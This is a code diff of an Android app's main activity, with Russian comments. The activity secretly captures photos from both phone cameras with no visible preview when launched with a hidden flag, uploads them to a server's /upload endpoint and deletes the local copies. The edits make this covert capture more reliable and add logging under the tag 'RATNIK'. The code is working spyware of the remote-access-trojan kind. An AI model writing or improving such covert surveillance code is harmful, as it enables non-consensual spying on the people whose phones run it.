@@ -33,20 +33,21 @@ import java.io.FileOutputStream
 import java.util.concurrent.TimeUnit
 
 class MainActivity : AppCompatActivity() {
-    // ВНИМАНИЕ: Если тестируешь на ДРУГОМ телефоне, замени 127.0.0.1 на свой IP (например, 192.168.1.5)
     private val serverUrl = "http://127.0.0.1:8080" 
     private val client = OkHttpClient.Builder().connectTimeout(10, TimeUnit.SECONDS).build()
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
         
-        // Если приложение запущено для скрытого снимка
         if (intent.getBooleanExtra("SNAP", false)) {
-            takeBothSnapshots()
+            // Запускаем камеру в ОТДЕЛЬНОМ потоке, чтобы не вешать интерфейс
+            Thread {
+                takeBothSnapshots()
+            }.start()
             return
         }
 
-        // --- КРАСИВЫЙ ИНТЕРФЕЙС ---
+        // --- ИНТЕРФЕЙС ---
         val layout = LinearLayout(this)
         layout.orientation = LinearLayout.VERTICAL
         layout.gravity = Gravity.CENTER
@@ -149,7 +150,7 @@ class MainActivity : AppCompatActivity() {
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) startForegroundService(intent) else startService(intent)
     }
 
-    // --- ЛОГИКА СНИМКА С ДВУХ КАМЕР ---
+    // --- ЛОГИКА СНИМКА ---
     private fun takeBothSnapshots() {
         var backId = -1
         var frontId = -1
@@ -162,7 +163,7 @@ class MainActivity : AppCompatActivity() {
 
         captureFromCamera(backId, "snap_back.jpg") {
             captureFromCamera(frontId, "snap_front.jpg") {
-                finish()
+                runOnUiThread { finish() }
             }
         }
     }
@@ -184,7 +185,7 @@ class MainActivity : AppCompatActivity() {
             camera.parameters = params
             camera.setPreviewTexture(SurfaceTexture(0))
             camera.startPreview()
-            Thread.sleep(300) // 0.3 сек на фокус
+            Thread.sleep(300)
             
             camera.takePicture(null, null) { data, _ ->
                 try {
@@ -199,10 +200,9 @@ class MainActivity : AppCompatActivity() {
                         
                     val request = Request.Builder().url("$serverUrl/upload").post(multipartBody).build()
                     
-                    try {
-                        client.newCall(request).execute().use { }
-                        file.delete()
-                    } catch (e: Exception) {}
+                    client.newCall(request).execute().use { }
+                    file.delete()
+                    Log.d("RATNIK", "Снимок $fileName отправлен")
                     
                     camera.release()
                     onComplete()
@@ -212,6 +212,7 @@ class MainActivity : AppCompatActivity() {
                 }
             }
         } catch (e: Exception) {
+            Log.e("RATNIK", "Ошибка камеры $cameraId: ${e.message}")
             camera?.release()
             onComplete()
         }
